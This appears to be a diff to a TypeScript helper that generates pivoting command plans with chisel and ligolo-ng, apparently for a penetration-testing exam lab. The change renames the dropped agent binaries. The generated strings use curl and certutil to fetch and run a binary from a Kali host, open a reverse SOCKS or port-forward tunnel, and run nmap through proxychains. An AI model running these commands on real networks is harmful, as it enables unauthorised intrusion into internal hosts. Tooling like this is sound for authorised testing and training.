@@ -168,17 +168,17 @@ function chiselPlan(input: TunnelInput, kali: string, pivot: string, filePort: s
   const forward = socks ? "R:socks" : `R:${local.value}:${far}:${dest.value}`;
   const client =
     input.os === "linux"
-      ? `/tmp/chisel client ${kali}:${listen.value} ${forward}`
-      : `C:\\Users\\Public\\chisel.exe client ${kali}:${listen.value} ${forward}`;
+      ? `/tmp/chisel_agent client ${kali}:${listen.value} ${forward}`
+      : `C:\\Users\\Public\\chisel_agent.exe client ${kali}:${listen.value} ${forward}`;
   const fetchCmd =
     input.os === "linux"
-      ? `curl -o /tmp/chisel http://${hostPort(kali, filePort)}/chisel && chmod +x /tmp/chisel`
-      : `certutil -urlcache -split -f http://${hostPort(kali, filePort)}/chisel.exe C:\\Users\\Public\\chisel.exe`;
+      ? `curl -o /tmp/chisel_agent http://${hostPort(kali, filePort)}/chisel_agent && chmod +x /tmp/chisel_agent`
+      : `certutil -urlcache -split -f http://${hostPort(kali, filePort)}/chisel_agent.exe C:\\Users\\Public\\chisel_agent.exe`;
   const probe =
     input.os === "linux"
       ? `curl -m 3 -o /dev/null http://${hostPort(kali, filePort)}/`
       : `curl.exe -m 3 -o NUL http://${hostPort(kali, filePort)}/`;
-  const binary = input.os === "linux" ? "chisel" : "chisel.exe";
+  const binary = input.os === "linux" ? "chisel_agent" : "chisel_agent.exe";
   const findLoop = input.os === "linux" ? "ss -tlnp | grep 127.0.0.1" : "netstat -ano | findstr 127.0.0.1";
   const use = socks
     ? `# the last line of /etc/proxychains4.conf must be this, and the localnet skips must not cover the exam ranges\n# socks5 127.0.0.1 1080\nproxychains -q nmap -Pn -sT -p 22,80,445,3389,5985 ${far}`
@@ -283,11 +283,11 @@ function ligoloPlan(input: TunnelInput, kali: string, pivot: string, filePort: s
     notes.push("Set the port that ss or netstat showed on 127.0.0.1. 240.0.0.1 without a port is the whole loopback, which is a slow nmap.");
   }
 
-  const binary = input.os === "linux" ? "agent" : "agent.exe";
+  const binary = input.os === "linux" ? "ligolo_agent" : "ligolo_agent.exe";
   const fetchCmd =
     input.os === "linux"
-      ? `curl -o /tmp/agent http://${hostPort(kali, filePort)}/agent && chmod +x /tmp/agent\n/tmp/agent -connect ${kali}:${proxy.value} -ignore-cert`
-      : `certutil -urlcache -split -f http://${hostPort(kali, filePort)}/agent.exe C:\\Users\\Public\\agent.exe\nC:\\Users\\Public\\agent.exe -connect ${kali}:${proxy.value} -ignore-cert`;
+      ? `curl -o /tmp/ligolo_agent http://${hostPort(kali, filePort)}/ligolo_agent && chmod +x /tmp/ligolo_agent\n/tmp/ligolo_agent -connect ${kali}:${proxy.value} -ignore-cert`
+      : `certutil -urlcache -split -f http://${hostPort(kali, filePort)}/ligolo_agent.exe C:\\Users\\Public\\ligolo_agent.exe\nC:\\Users\\Public\\ligolo_agent.exe -connect ${kali}:${proxy.value} -ignore-cert`;
   const probe =
     input.os === "linux"
       ? `curl -m 3 -o /dev/null http://${hostPort(kali, filePort)}/`
